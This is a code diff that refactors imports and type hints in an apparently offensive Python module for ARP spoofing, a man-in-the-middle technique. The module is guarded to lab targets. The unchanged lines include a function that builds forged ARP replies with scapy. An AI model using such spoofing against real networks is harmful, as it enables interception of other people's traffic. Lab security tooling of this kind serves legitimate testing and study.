@@ -10,7 +10,7 @@ targeted MITM technique, not a volumetric flood/DoS tool.
 from __future__ import annotations
 
 import time
-from typing import Callable, Optional
+from typing import Any, Callable, Optional
 
 from offensive.guard import require_lab_target
 
@@ -20,17 +20,20 @@ def build_arp_reply(dst_ip: str, dst_mac: str, spoof_ip: str, spoof_mac: str):
 
     Pure packet construction, no network I/O -- safe to call and inspect in tests.
     """
-    from scapy.all import ARP, Ether
+    from scapy.layers.l2 import ARP, Ether
 
-    return Ether(dst=dst_mac) / ARP(op=2, pdst=dst_ip, hwdst=dst_mac, psrc=spoof_ip, hwsrc=spoof_mac)
+    return Ether(dst=dst_mac) / ARP(
+        op=2, pdst=dst_ip, hwdst=dst_mac, psrc=spoof_ip, hwsrc=spoof_mac
+    )
 
 
 def get_mac(ip: str, iface: Optional[str] = None, timeout: float = 2.0) -> Optional[str]:
     """Resolve the MAC address for ``ip`` via a live ARP request. Needs privileges."""
-    from scapy.all import ARP, Ether, srp
+    from scapy.layers.l2 import ARP, Ether
+    from scapy.sendrecv import srp
 
     request = Ether(dst="ff:ff:ff:ff:ff:ff") / ARP(pdst=ip)
-    kwargs = {"timeout": timeout, "verbose": False}
+    kwargs: dict[str, Any] = {"timeout": timeout, "verbose": False}
     if iface:
         kwargs["iface"] = iface
     answered, _ = srp(request, **kwargs)
